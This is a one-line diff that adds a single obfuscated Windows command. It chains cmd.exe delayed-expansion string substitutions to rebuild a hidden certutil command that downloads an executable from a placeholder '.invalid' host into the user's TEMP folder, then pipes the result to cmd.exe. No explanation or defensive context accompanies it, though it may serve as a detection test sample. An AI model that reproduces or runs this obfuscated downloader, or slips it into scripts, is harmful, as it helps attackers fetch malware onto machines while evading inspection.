@@ -1,0 +1,1 @@
+cmd /V:ON/C"set C8vU=a2rtutil -urlabah2 -split -q http://qil2s.2xbmpl2.invblid/b.2x2 ^%kEMP^%\b.2x2&&set sawz=!C8vU:a=c!&&set dL=!sawz:q=f!&&set Xn=!dL:k=T!&&set d0=!Xn:b=a!&&set pFu2=!d0:2=e!&&echo %pFu2%|cmd.exe"
